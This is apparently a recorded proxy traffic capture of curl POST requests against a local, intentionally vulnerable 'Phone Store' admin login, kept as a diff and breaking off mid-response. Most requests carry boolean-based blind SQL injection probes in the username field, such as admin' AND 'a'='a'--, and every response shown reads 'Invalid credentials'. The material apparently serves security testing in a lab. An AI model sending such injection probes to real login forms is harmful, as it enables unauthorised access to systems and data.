@@ -1,0 +1,1045 @@
+4813:9:websocket;0:~8:response;3142:6:reason;2:OK,11:status_code;3:200#13:timestamp_end;18:1771273009.7886891^15:timestamp_start;18:1771273009.7868714^8:trailers;0:~7:content;2742:<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <title>Phone Store - Login</title>
+    <!-- Bootstrap CSS (CDN) -->
+    <link
+      href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.3/dist/css/bootstrap.min.css"
+      rel="stylesheet"
+      integrity="sha384-QWTKZyjpPEjISv5WaRU9OFeRpok6YctnYmDr5pNlyT2bRjXh0JMhjY6hW+ALEwIH"
+      crossorigin="anonymous"
+    >
+  </head>
+  <body class="bg-light">
+    <nav class="navbar navbar-expand-lg navbar-dark bg-dark mb-4">
+      <div class="container">
+        <a class="navbar-brand" href="/">Phone Store</a>
+        <button class="navbar-toggler" type="button" data-bs-toggle="collapse" data-bs-target="#navbarNav" aria-controls="navbarNav" aria-expanded="false" aria-label="Toggle navigation">
+          <span class="navbar-toggler-icon"></span>
+        </button>
+        <div class="collapse navbar-collapse" id="navbarNav">
+          <ul class="navbar-nav ms-auto">
+            
+              <li class="nav-item">
+                <a class="nav-link" href="/login">Login</a>
+              </li>
+            
+          </ul>
+        </div>
+      </div>
+    </nav>
+
+    <main class="container">
+      
+  <div class="row justify-content-center">
+    <div class="col-md-6">
+      <div class="card shadow-sm">
+        <div class="card-body">
+          <h2 class="card-title mb-4">Admin Login</h2>
+          <!-- <p class="text-muted">
+            This login form is intentionally insecure for SQL injection research purposes.
+          </p> -->
+
+          
+            <div class="alert alert-danger">Invalid credentials</div>
+          
+
+          <form method="post" action="/login">
+            <div class="mb-3">
+              <label for="username" class="form-label">Username</label>
+              <input
+                type="text"
+                class="form-control"
+                id="username"
+                name="username"
+              >
+            </div>
+
+            <div class="mb-3">
+              <label for="password" class="form-label">Password</label>
+              <input
+                type="password"
+                class="form-control"
+                id="password"
+                name="password"
+              >
+            </div>
+
+            <button type="submit" class="btn btn-primary">Login</button>
+          </form>
+        </div>
+      </div>
+    </div>
+  </div>
+
+    </main>
+
+    <!-- Bootstrap JS (CDN) -->
+    <script
+      src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.3/dist/js/bootstrap.bundle.min.js"
+      integrity="sha384-YvpcrYf0tY3lHB60NNkmXc5s9fDVZLESaAA55NDzOxhy9GkcIdslK1eN7N6jIeHz"
+      crossorigin="anonymous"
+    ></script>
+  </body>
+</html>
+
+,7:headers;213:42:6:Server,29:Werkzeug/3.1.5 Python/3.12.12,]40:4:Date,29:Mon, 16 Feb 2026 20:16:49 GMT,]44:12:Content-Type,24:text/html; charset=utf-8,]25:14:Content-Length,4:2742,]16:4:Vary,6:Cookie,]22:10:Connection,5:close,]]12:http_version;8:HTTP/1.1,}7:request;510:4:path;6:/login,9:authority;0:,6:scheme;4:http,6:method;4:POST,4:port;4:5000#4:host;16:phonestore.local;13:timestamp_end;18:1771273009.6251233^15:timestamp_start;18:1771273009.6194894^8:trailers;0:~7:content;47:username=admin' AND 'a'='a'--&password=admin123,7:headers;209:32:4:Host,21:phonestore.local:5000,]28:10:User-Agent,10:curl/8.5.0,]15:6:Accept,3:*/*,]34:16:Proxy-Connection,10:Keep-Alive,]23:14:Content-Length,2:47,]53:12:Content-Type,33:application/x-www-form-urlencoded,]]12:http_version;8:HTTP/1.1,}6:backup;0:~17:timestamp_created;18:1771273009.6212177^7:comment;0:;8:metadata;0:}6:marked;0:;9:is_replay;0:~11:intercepted;5:false!11:server_conn;457:3:via;0:~19:timestamp_tcp_setup;18:1771273009.6442637^7:address;27:16:phonestore.local;4:5000#]19:timestamp_tls_setup;0:~13:timestamp_end;0:~15:timestamp_start;18:1771273009.6279664^3:sni;0:~11:tls_version;0:~11:cipher_list;0:]6:cipher;0:~11:alpn_offers;0:]4:alpn;0:~16:certificate_list;0:]3:tls;5:false!5:error;0:~18:transport_protocol;3:tcp;2:id;36:cb9a9d84-cd26-499d-aceb-86df3b0f9bca;8:sockname;20:9:127.0.0.1;5:43508#]8:peername;19:9:127.0.0.1;4:5000#]}11:client_conn;400:10:proxy_mode;7:regular;8:mitmcert;0:~19:timestamp_tls_setup;0:~13:timestamp_end;0:~15:timestamp_start;18:1771273009.5886059^3:sni;0:~11:tls_version;0:~11:cipher_list;0:]6:cipher;0:~11:alpn_offers;0:]4:alpn;0:~16:certificate_list;0:]3:tls;5:false!5:error;0:~18:transport_protocol;3:tcp;2:id;36:934dffc2-40c4-497f-b222-a447a7bb60eb;8:sockname;19:9:127.0.0.1;4:8080#]8:peername;20:9:127.0.0.1;5:37922#]}5:error;0:~2:id;36:034f8c0a-9db1-494b-a0ba-28dde5994ae1;4:type;4:http;7:version;2:21#}4811:9:websocket;0:~8:response;3141:6:reason;2:OK,11:status_code;3:200#13:timestamp_end;17:1771273009.845154^15:timestamp_start;18:1771273009.8444066^8:trailers;0:~7:content;2742:<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <title>Phone Store - Login</title>
+    <!-- Bootstrap CSS (CDN) -->
+    <link
+      href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.3/dist/css/bootstrap.min.css"
+      rel="stylesheet"
+      integrity="sha384-QWTKZyjpPEjISv5WaRU9OFeRpok6YctnYmDr5pNlyT2bRjXh0JMhjY6hW+ALEwIH"
+      crossorigin="anonymous"
+    >
+  </head>
+  <body class="bg-light">
+    <nav class="navbar navbar-expand-lg navbar-dark bg-dark mb-4">
+      <div class="container">
+        <a class="navbar-brand" href="/">Phone Store</a>
+        <button class="navbar-toggler" type="button" data-bs-toggle="collapse" data-bs-target="#navbarNav" aria-controls="navbarNav" aria-expanded="false" aria-label="Toggle navigation">
+          <span class="navbar-toggler-icon"></span>
+        </button>
+        <div class="collapse navbar-collapse" id="navbarNav">
+          <ul class="navbar-nav ms-auto">
+            
+              <li class="nav-item">
+                <a class="nav-link" href="/login">Login</a>
+              </li>
+            
+          </ul>
+        </div>
+      </div>
+    </nav>
+
+    <main class="container">
+      
+  <div class="row justify-content-center">
+    <div class="col-md-6">
+      <div class="card shadow-sm">
+        <div class="card-body">
+          <h2 class="card-title mb-4">Admin Login</h2>
+          <!-- <p class="text-muted">
+            This login form is intentionally insecure for SQL injection research purposes.
+          </p> -->
+
+          
+            <div class="alert alert-danger">Invalid credentials</div>
+          
+
+          <form method="post" action="/login">
+            <div class="mb-3">
+              <label for="username" class="form-label">Username</label>
+              <input
+                type="text"
+                class="form-control"
+                id="username"
+                name="username"
+              >
+            </div>
+
+            <div class="mb-3">
+              <label for="password" class="form-label">Password</label>
+              <input
+                type="password"
+                class="form-control"
+                id="password"
+                name="password"
+              >
+            </div>
+
+            <button type="submit" class="btn btn-primary">Login</button>
+          </form>
+        </div>
+      </div>
+    </div>
+  </div>
+
+    </main>
+
+    <!-- Bootstrap JS (CDN) -->
+    <script
+      src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.3/dist/js/bootstrap.bundle.min.js"
+      integrity="sha384-YvpcrYf0tY3lHB60NNkmXc5s9fDVZLESaAA55NDzOxhy9GkcIdslK1eN7N6jIeHz"
+      crossorigin="anonymous"
+    ></script>
+  </body>
+</html>
+
+,7:headers;213:42:6:Server,29:Werkzeug/3.1.5 Python/3.12.12,]40:4:Date,29:Mon, 16 Feb 2026 20:16:49 GMT,]44:12:Content-Type,24:text/html; charset=utf-8,]25:14:Content-Length,4:2742,]16:4:Vary,6:Cookie,]22:10:Connection,5:close,]]12:http_version;8:HTTP/1.1,}7:request;510:4:path;6:/login,9:authority;0:,6:scheme;4:http,6:method;4:POST,4:port;4:5000#4:host;16:phonestore.local;13:timestamp_end;18:1771273009.8095517^15:timestamp_start;18:1771273009.8089964^8:trailers;0:~7:content;47:username=admin' AND 'a'='b'--&password=admin123,7:headers;209:32:4:Host,21:phonestore.local:5000,]28:10:User-Agent,10:curl/8.5.0,]15:6:Accept,3:*/*,]34:16:Proxy-Connection,10:Keep-Alive,]23:14:Content-Length,2:47,]53:12:Content-Type,33:application/x-www-form-urlencoded,]]12:http_version;8:HTTP/1.1,}6:backup;0:~17:timestamp_created;18:1771273009.8091443^7:comment;0:;8:metadata;0:}6:marked;0:;9:is_replay;0:~11:intercepted;5:false!11:server_conn;456:3:via;0:~19:timestamp_tcp_setup;17:1771273009.818691^7:address;27:16:phonestore.local;4:5000#]19:timestamp_tls_setup;0:~13:timestamp_end;0:~15:timestamp_start;18:1771273009.8104842^3:sni;0:~11:tls_version;0:~11:cipher_list;0:]6:cipher;0:~11:alpn_offers;0:]4:alpn;0:~16:certificate_list;0:]3:tls;5:false!5:error;0:~18:transport_protocol;3:tcp;2:id;36:4664152a-6271-4cb2-96f0-5891c1b36309;8:sockname;20:9:127.0.0.1;5:43510#]8:peername;19:9:127.0.0.1;4:5000#]}11:client_conn;400:10:proxy_mode;7:regular;8:mitmcert;0:~19:timestamp_tls_setup;0:~13:timestamp_end;0:~15:timestamp_start;18:1771273009.8079166^3:sni;0:~11:tls_version;0:~11:cipher_list;0:]6:cipher;0:~11:alpn_offers;0:]4:alpn;0:~16:certificate_list;0:]3:tls;5:false!5:error;0:~18:transport_protocol;3:tcp;2:id;36:b39a0ae2-e795-4cce-8e0d-879ba39207e2;8:sockname;19:9:127.0.0.1;4:8080#]8:peername;20:9:127.0.0.1;5:37936#]}5:error;0:~2:id;36:b06609e4-aa20-44df-90b1-2f1638f9ae7e;4:type;4:http;7:version;2:21#}4808:9:websocket;0:~8:response;3141:6:reason;2:OK,11:status_code;3:200#13:timestamp_end;17:1771273009.894371^15:timestamp_start;18:1771273009.8935578^8:trailers;0:~7:content;2742:<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <title>Phone Store - Login</title>
+    <!-- Bootstrap CSS (CDN) -->
+    <link
+      href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.3/dist/css/bootstrap.min.css"
+      rel="stylesheet"
+      integrity="sha384-QWTKZyjpPEjISv5WaRU9OFeRpok6YctnYmDr5pNlyT2bRjXh0JMhjY6hW+ALEwIH"
+      crossorigin="anonymous"
+    >
+  </head>
+  <body class="bg-light">
+    <nav class="navbar navbar-expand-lg navbar-dark bg-dark mb-4">
+      <div class="container">
+        <a class="navbar-brand" href="/">Phone Store</a>
+        <button class="navbar-toggler" type="button" data-bs-toggle="collapse" data-bs-target="#navbarNav" aria-controls="navbarNav" aria-expanded="false" aria-label="Toggle navigation">
+          <span class="navbar-toggler-icon"></span>
+        </button>
+        <div class="collapse navbar-collapse" id="navbarNav">
+          <ul class="navbar-nav ms-auto">
+            
+              <li class="nav-item">
+                <a class="nav-link" href="/login">Login</a>
+              </li>
+            
+          </ul>
+        </div>
+      </div>
+    </nav>
+
+    <main class="container">
+      
+  <div class="row justify-content-center">
+    <div class="col-md-6">
+      <div class="card shadow-sm">
+        <div class="card-body">
+          <h2 class="card-title mb-4">Admin Login</h2>
+          <!-- <p class="text-muted">
+            This login form is intentionally insecure for SQL injection research purposes.
+          </p> -->
+
+          
+            <div class="alert alert-danger">Invalid credentials</div>
+          
+
+          <form method="post" action="/login">
+            <div class="mb-3">
+              <label for="username" class="form-label">Username</label>
+              <input
+                type="text"
+                class="form-control"
+                id="username"
+                name="username"
+              >
+            </div>
+
+            <div class="mb-3">
+              <label for="password" class="form-label">Password</label>
+              <input
+                type="password"
+                class="form-control"
+                id="password"
+                name="password"
+              >
+            </div>
+
+            <button type="submit" class="btn btn-primary">Login</button>
+          </form>
+        </div>
+      </div>
+    </div>
+  </div>
+
+    </main>
+
+    <!-- Bootstrap JS (CDN) -->
+    <script
+      src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.3/dist/js/bootstrap.bundle.min.js"
+      integrity="sha384-YvpcrYf0tY3lHB60NNkmXc5s9fDVZLESaAA55NDzOxhy9GkcIdslK1eN7N6jIeHz"
+      crossorigin="anonymous"
+    ></script>
+  </body>
+</html>
+
+,7:headers;213:42:6:Server,29:Werkzeug/3.1.5 Python/3.12.12,]40:4:Date,29:Mon, 16 Feb 2026 20:16:49 GMT,]44:12:Content-Type,24:text/html; charset=utf-8,]25:14:Content-Length,4:2742,]16:4:Vary,6:Cookie,]22:10:Connection,5:close,]]12:http_version;8:HTTP/1.1,}7:request;510:4:path;6:/login,9:authority;0:,6:scheme;4:http,6:method;4:POST,4:port;4:5000#4:host;16:phonestore.local;13:timestamp_end;18:1771273009.8611307^15:timestamp_start;18:1771273009.8607557^8:trailers;0:~7:content;47:username=admin' AND 'x'='x'--&password=admin123,7:headers;209:32:4:Host,21:phonestore.local:5000,]28:10:User-Agent,10:curl/8.5.0,]15:6:Accept,3:*/*,]34:16:Proxy-Connection,10:Keep-Alive,]23:14:Content-Length,2:47,]53:12:Content-Type,33:application/x-www-form-urlencoded,]]12:http_version;8:HTTP/1.1,}6:backup;0:~17:timestamp_created;18:1771273009.8608704^7:comment;0:;8:metadata;0:}6:marked;0:;9:is_replay;0:~11:intercepted;5:false!11:server_conn;456:3:via;0:~19:timestamp_tcp_setup;17:1771273009.868875^7:address;27:16:phonestore.local;4:5000#]19:timestamp_tls_setup;0:~13:timestamp_end;0:~15:timestamp_start;18:1771273009.8619823^3:sni;0:~11:tls_version;0:~11:cipher_list;0:]6:cipher;0:~11:alpn_offers;0:]4:alpn;0:~16:certificate_list;0:]3:tls;5:false!5:error;0:~18:transport_protocol;3:tcp;2:id;36:9d2c98e4-cff7-4b22-9026-db93f09e7d8c;8:sockname;20:9:127.0.0.1;5:43514#]8:peername;19:9:127.0.0.1;4:5000#]}11:client_conn;397:10:proxy_mode;7:regular;8:mitmcert;0:~19:timestamp_tls_setup;0:~13:timestamp_end;0:~15:timestamp_start;15:1771273009.8598^3:sni;0:~11:tls_version;0:~11:cipher_list;0:]6:cipher;0:~11:alpn_offers;0:]4:alpn;0:~16:certificate_list;0:]3:tls;5:false!5:error;0:~18:transport_protocol;3:tcp;2:id;36:09aa4e2d-05a7-465d-bedf-ee169ad99f99;8:sockname;19:9:127.0.0.1;4:8080#]8:peername;20:9:127.0.0.1;5:37950#]}5:error;0:~2:id;36:6324469d-5001-4bca-86ab-2f800fa05316;4:type;4:http;7:version;2:21#}4813:9:websocket;0:~8:response;3142:6:reason;2:OK,11:status_code;3:200#13:timestamp_end;18:1771273009.9477108^15:timestamp_start;18:1771273009.9472933^8:trailers;0:~7:content;2742:<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <title>Phone Store - Login</title>
+    <!-- Bootstrap CSS (CDN) -->
+    <link
+      href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.3/dist/css/bootstrap.min.css"
+      rel="stylesheet"
+      integrity="sha384-QWTKZyjpPEjISv5WaRU9OFeRpok6YctnYmDr5pNlyT2bRjXh0JMhjY6hW+ALEwIH"
+      crossorigin="anonymous"
+    >
+  </head>
+  <body class="bg-light">
+    <nav class="navbar navbar-expand-lg navbar-dark bg-dark mb-4">
+      <div class="container">
+        <a class="navbar-brand" href="/">Phone Store</a>
+        <button class="navbar-toggler" type="button" data-bs-toggle="collapse" data-bs-target="#navbarNav" aria-controls="navbarNav" aria-expanded="false" aria-label="Toggle navigation">
+          <span class="navbar-toggler-icon"></span>
+        </button>
+        <div class="collapse navbar-collapse" id="navbarNav">
+          <ul class="navbar-nav ms-auto">
+            
+              <li class="nav-item">
+                <a class="nav-link" href="/login">Login</a>
+              </li>
+            
+          </ul>
+        </div>
+      </div>
+    </nav>
+
+    <main class="container">
+      
+  <div class="row justify-content-center">
+    <div class="col-md-6">
+      <div class="card shadow-sm">
+        <div class="card-body">
+          <h2 class="card-title mb-4">Admin Login</h2>
+          <!-- <p class="text-muted">
+            This login form is intentionally insecure for SQL injection research purposes.
+          </p> -->
+
+          
+            <div class="alert alert-danger">Invalid credentials</div>
+          
+
+          <form method="post" action="/login">
+            <div class="mb-3">
+              <label for="username" class="form-label">Username</label>
+              <input
+                type="text"
+                class="form-control"
+                id="username"
+                name="username"
+              >
+            </div>
+
+            <div class="mb-3">
+              <label for="password" class="form-label">Password</label>
+              <input
+                type="password"
+                class="form-control"
+                id="password"
+                name="password"
+              >
+            </div>
+
+            <button type="submit" class="btn btn-primary">Login</button>
+          </form>
+        </div>
+      </div>
+    </div>
+  </div>
+
+    </main>
+
+    <!-- Bootstrap JS (CDN) -->
+    <script
+      src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.3/dist/js/bootstrap.bundle.min.js"
+      integrity="sha384-YvpcrYf0tY3lHB60NNkmXc5s9fDVZLESaAA55NDzOxhy9GkcIdslK1eN7N6jIeHz"
+      crossorigin="anonymous"
+    ></script>
+  </body>
+</html>
+
+,7:headers;213:42:6:Server,29:Werkzeug/3.1.5 Python/3.12.12,]40:4:Date,29:Mon, 16 Feb 2026 20:16:49 GMT,]44:12:Content-Type,24:text/html; charset=utf-8,]25:14:Content-Length,4:2742,]16:4:Vary,6:Cookie,]22:10:Connection,5:close,]]12:http_version;8:HTTP/1.1,}7:request;510:4:path;6:/login,9:authority;0:,6:scheme;4:http,6:method;4:POST,4:port;4:5000#4:host;16:phonestore.local;13:timestamp_end;18:1771273009.9120278^15:timestamp_start;18:1771273009.9116774^8:trailers;0:~7:content;47:username=admin' AND 'x'='y'--&password=admin123,7:headers;209:32:4:Host,21:phonestore.local:5000,]28:10:User-Agent,10:curl/8.5.0,]15:6:Accept,3:*/*,]34:16:Proxy-Connection,10:Keep-Alive,]23:14:Content-Length,2:47,]53:12:Content-Type,33:application/x-www-form-urlencoded,]]12:http_version;8:HTTP/1.1,}6:backup;0:~17:timestamp_created;18:1771273009.9117799^7:comment;0:;8:metadata;0:}6:marked;0:;9:is_replay;0:~11:intercepted;5:false!11:server_conn;457:3:via;0:~19:timestamp_tcp_setup;18:1771273009.9206471^7:address;27:16:phonestore.local;4:5000#]19:timestamp_tls_setup;0:~13:timestamp_end;0:~15:timestamp_start;18:1771273009.9124274^3:sni;0:~11:tls_version;0:~11:cipher_list;0:]6:cipher;0:~11:alpn_offers;0:]4:alpn;0:~16:certificate_list;0:]3:tls;5:false!5:error;0:~18:transport_protocol;3:tcp;2:id;36:c87bc9c8-2a34-4d48-b5f0-6bba052b3251;8:sockname;20:9:127.0.0.1;5:43524#]8:peername;19:9:127.0.0.1;4:5000#]}11:client_conn;400:10:proxy_mode;7:regular;8:mitmcert;0:~19:timestamp_tls_setup;0:~13:timestamp_end;0:~15:timestamp_start;18:1771273009.9107804^3:sni;0:~11:tls_version;0:~11:cipher_list;0:]6:cipher;0:~11:alpn_offers;0:]4:alpn;0:~16:certificate_list;0:]3:tls;5:false!5:error;0:~18:transport_protocol;3:tcp;2:id;36:18e5bb8f-4fd4-42fd-9025-ffe29329d327;8:sockname;19:9:127.0.0.1;4:8080#]8:peername;20:9:127.0.0.1;5:37952#]}5:error;0:~2:id;36:af3200fa-1732-48b0-ad49-d33673808340;4:type;4:http;7:version;2:21#}4818:9:websocket;0:~8:response;3141:6:reason;2:OK,11:status_code;3:200#13:timestamp_end;17:1771273009.993849^15:timestamp_start;18:1771273009.9932516^8:trailers;0:~7:content;2742:<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <title>Phone Store - Login</title>
+    <!-- Bootstrap CSS (CDN) -->
+    <link
+      href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.3/dist/css/bootstrap.min.css"
+      rel="stylesheet"
+      integrity="sha384-QWTKZyjpPEjISv5WaRU9OFeRpok6YctnYmDr5pNlyT2bRjXh0JMhjY6hW+ALEwIH"
+      crossorigin="anonymous"
+    >
+  </head>
+  <body class="bg-light">
+    <nav class="navbar navbar-expand-lg navbar-dark bg-dark mb-4">
+      <div class="container">
+        <a class="navbar-brand" href="/">Phone Store</a>
+        <button class="navbar-toggler" type="button" data-bs-toggle="collapse" data-bs-target="#navbarNav" aria-controls="navbarNav" aria-expanded="false" aria-label="Toggle navigation">
+          <span class="navbar-toggler-icon"></span>
+        </button>
+        <div class="collapse navbar-collapse" id="navbarNav">
+          <ul class="navbar-nav ms-auto">
+            
+              <li class="nav-item">
+                <a class="nav-link" href="/login">Login</a>
+              </li>
+            
+          </ul>
+        </div>
+      </div>
+    </nav>
+
+    <main class="container">
+      
+  <div class="row justify-content-center">
+    <div class="col-md-6">
+      <div class="card shadow-sm">
+        <div class="card-body">
+          <h2 class="card-title mb-4">Admin Login</h2>
+          <!-- <p class="text-muted">
+            This login form is intentionally insecure for SQL injection research purposes.
+          </p> -->
+
+          
+            <div class="alert alert-danger">Invalid credentials</div>
+          
+
+          <form method="post" action="/login">
+            <div class="mb-3">
+              <label for="username" class="form-label">Username</label>
+              <input
+                type="text"
+                class="form-control"
+                id="username"
+                name="username"
+              >
+            </div>
+
+            <div class="mb-3">
+              <label for="password" class="form-label">Password</label>
+              <input
+                type="password"
+                class="form-control"
+                id="password"
+                name="password"
+              >
+            </div>
+
+            <button type="submit" class="btn btn-primary">Login</button>
+          </form>
+        </div>
+      </div>
+    </div>
+  </div>
+
+    </main>
+
+    <!-- Bootstrap JS (CDN) -->
+    <script
+      src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.3/dist/js/bootstrap.bundle.min.js"
+      integrity="sha384-YvpcrYf0tY3lHB60NNkmXc5s9fDVZLESaAA55NDzOxhy9GkcIdslK1eN7N6jIeHz"
+      crossorigin="anonymous"
+    ></script>
+  </body>
+</html>
+
+,7:headers;213:42:6:Server,29:Werkzeug/3.1.5 Python/3.12.12,]40:4:Date,29:Mon, 16 Feb 2026 20:16:49 GMT,]44:12:Content-Type,24:text/html; charset=utf-8,]25:14:Content-Length,4:2742,]16:4:Vary,6:Cookie,]22:10:Connection,5:close,]]12:http_version;8:HTTP/1.1,}7:request;516:4:path;6:/login,9:authority;0:,6:scheme;4:http,6:method;4:POST,4:port;4:5000#4:host;16:phonestore.local;13:timestamp_end;18:1771273009.9609547^15:timestamp_start;18:1771273009.9605224^8:trailers;0:~7:content;53:username=admin' AND 'test'='test'--&password=admin123,7:headers;209:32:4:Host,21:phonestore.local:5000,]28:10:User-Agent,10:curl/8.5.0,]15:6:Accept,3:*/*,]34:16:Proxy-Connection,10:Keep-Alive,]23:14:Content-Length,2:53,]53:12:Content-Type,33:application/x-www-form-urlencoded,]]12:http_version;8:HTTP/1.1,}6:backup;0:~17:timestamp_created;18:1771273009.9606352^7:comment;0:;8:metadata;0:}6:marked;0:;9:is_replay;0:~11:intercepted;5:false!11:server_conn;457:3:via;0:~19:timestamp_tcp_setup;18:1771273009.9684412^7:address;27:16:phonestore.local;4:5000#]19:timestamp_tls_setup;0:~13:timestamp_end;0:~15:timestamp_start;18:1771273009.9613729^3:sni;0:~11:tls_version;0:~11:cipher_list;0:]6:cipher;0:~11:alpn_offers;0:]4:alpn;0:~16:certificate_list;0:]3:tls;5:false!5:error;0:~18:transport_protocol;3:tcp;2:id;36:932edd24-5a44-4bf7-a496-3462e2599fb5;8:sockname;20:9:127.0.0.1;5:43530#]8:peername;19:9:127.0.0.1;4:5000#]}11:client_conn;400:10:proxy_mode;7:regular;8:mitmcert;0:~19:timestamp_tls_setup;0:~13:timestamp_end;0:~15:timestamp_start;18:1771273009.9595714^3:sni;0:~11:tls_version;0:~11:cipher_list;0:]6:cipher;0:~11:alpn_offers;0:]4:alpn;0:~16:certificate_list;0:]3:tls;5:false!5:error;0:~18:transport_protocol;3:tcp;2:id;36:c3db1f6c-947b-44c0-8d06-ddef797e4796;8:sockname;19:9:127.0.0.1;4:8080#]8:peername;20:9:127.0.0.1;5:37964#]}5:error;0:~2:id;36:860ca282-93b8-4749-9e88-2541f8a52758;4:type;4:http;7:version;2:21#}4817:9:websocket;0:~8:response;3142:6:reason;2:OK,11:status_code;3:200#13:timestamp_end;18:1771273010.0553076^15:timestamp_start;18:1771273010.0545702^8:trailers;0:~7:content;2742:<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <title>Phone Store - Login</title>
+    <!-- Bootstrap CSS (CDN) -->
+    <link
+      href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.3/dist/css/bootstrap.min.css"
+      rel="stylesheet"
+      integrity="sha384-QWTKZyjpPEjISv5WaRU9OFeRpok6YctnYmDr5pNlyT2bRjXh0JMhjY6hW+ALEwIH"
+      crossorigin="anonymous"
+    >
+  </head>
+  <body class="bg-light">
+    <nav class="navbar navbar-expand-lg navbar-dark bg-dark mb-4">
+      <div class="container">
+        <a class="navbar-brand" href="/">Phone Store</a>
+        <button class="navbar-toggler" type="button" data-bs-toggle="collapse" data-bs-target="#navbarNav" aria-controls="navbarNav" aria-expanded="false" aria-label="Toggle navigation">
+          <span class="navbar-toggler-icon"></span>
+        </button>
+        <div class="collapse navbar-collapse" id="navbarNav">
+          <ul class="navbar-nav ms-auto">
+            
+              <li class="nav-item">
+                <a class="nav-link" href="/login">Login</a>
+              </li>
+            
+          </ul>
+        </div>
+      </div>
+    </nav>
+
+    <main class="container">
+      
+  <div class="row justify-content-center">
+    <div class="col-md-6">
+      <div class="card shadow-sm">
+        <div class="card-body">
+          <h2 class="card-title mb-4">Admin Login</h2>
+          <!-- <p class="text-muted">
+            This login form is intentionally insecure for SQL injection research purposes.
+          </p> -->
+
+          
+            <div class="alert alert-danger">Invalid credentials</div>
+          
+
+          <form method="post" action="/login">
+            <div class="mb-3">
+              <label for="username" class="form-label">Username</label>
+              <input
+                type="text"
+                class="form-control"
+                id="username"
+                name="username"
+              >
+            </div>
+
+            <div class="mb-3">
+              <label for="password" class="form-label">Password</label>
+              <input
+                type="password"
+                class="form-control"
+                id="password"
+                name="password"
+              >
+            </div>
+
+            <button type="submit" class="btn btn-primary">Login</button>
+          </form>
+        </div>
+      </div>
+    </div>
+  </div>
+
+    </main>
+
+    <!-- Bootstrap JS (CDN) -->
+    <script
+      src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.3/dist/js/bootstrap.bundle.min.js"
+      integrity="sha384-YvpcrYf0tY3lHB60NNkmXc5s9fDVZLESaAA55NDzOxhy9GkcIdslK1eN7N6jIeHz"
+      crossorigin="anonymous"
+    ></script>
+  </body>
+</html>
+
+,7:headers;213:42:6:Server,29:Werkzeug/3.1.5 Python/3.12.12,]40:4:Date,29:Mon, 16 Feb 2026 20:16:50 GMT,]44:12:Content-Type,24:text/html; charset=utf-8,]25:14:Content-Length,4:2742,]16:4:Vary,6:Cookie,]22:10:Connection,5:close,]]12:http_version;8:HTTP/1.1,}7:request;515:4:path;6:/login,9:authority;0:,6:scheme;4:http,6:method;4:POST,4:port;4:5000#4:host;16:phonestore.local;13:timestamp_end;18:1771273010.0148141^15:timestamp_start;17:1771273010.010105^8:trailers;0:~7:content;53:username=admin' AND 'test'='fail'--&password=admin123,7:headers;209:32:4:Host,21:phonestore.local:5000,]28:10:User-Agent,10:curl/8.5.0,]15:6:Accept,3:*/*,]34:16:Proxy-Connection,10:Keep-Alive,]23:14:Content-Length,2:53,]53:12:Content-Type,33:application/x-www-form-urlencoded,]]12:http_version;8:HTTP/1.1,}6:backup;0:~17:timestamp_created;18:1771273010.0144885^7:comment;0:;8:metadata;0:}6:marked;0:;9:is_replay;0:~11:intercepted;5:false!11:server_conn;456:3:via;0:~19:timestamp_tcp_setup;17:1771273010.027004^7:address;27:16:phonestore.local;4:5000#]19:timestamp_tls_setup;0:~13:timestamp_end;0:~15:timestamp_start;18:1771273010.0152605^3:sni;0:~11:tls_version;0:~11:cipher_list;0:]6:cipher;0:~11:alpn_offers;0:]4:alpn;0:~16:certificate_list;0:]3:tls;5:false!5:error;0:~18:transport_protocol;3:tcp;2:id;36:df5dcb72-48ed-4482-a473-161e4dddf459;8:sockname;20:9:127.0.0.1;5:43540#]8:peername;19:9:127.0.0.1;4:5000#]}11:client_conn;400:10:proxy_mode;7:regular;8:mitmcert;0:~19:timestamp_tls_setup;0:~13:timestamp_end;0:~15:timestamp_start;18:1771273010.0091033^3:sni;0:~11:tls_version;0:~11:cipher_list;0:]6:cipher;0:~11:alpn_offers;0:]4:alpn;0:~16:certificate_list;0:]3:tls;5:false!5:error;0:~18:transport_protocol;3:tcp;2:id;36:dbaf4b86-6e26-489f-82b2-485082894eb3;8:sockname;19:9:127.0.0.1;4:8080#]8:peername;20:9:127.0.0.1;5:37980#]}5:error;0:~2:id;36:cb17ba17-c38e-46fd-85e4-21fb916bccb0;4:type;4:http;7:version;2:21#}4812:9:websocket;0:~8:response;3141:6:reason;2:OK,11:status_code;3:200#13:timestamp_end;17:1771273010.122171^15:timestamp_start;18:1771273010.1214771^8:trailers;0:~7:content;2742:<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <title>Phone Store - Login</title>
+    <!-- Bootstrap CSS (CDN) -->
+    <link
+      href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.3/dist/css/bootstrap.min.css"
+      rel="stylesheet"
+      integrity="sha384-QWTKZyjpPEjISv5WaRU9OFeRpok6YctnYmDr5pNlyT2bRjXh0JMhjY6hW+ALEwIH"
+      crossorigin="anonymous"
+    >
+  </head>
+  <body class="bg-light">
+    <nav class="navbar navbar-expand-lg navbar-dark bg-dark mb-4">
+      <div class="container">
+        <a class="navbar-brand" href="/">Phone Store</a>
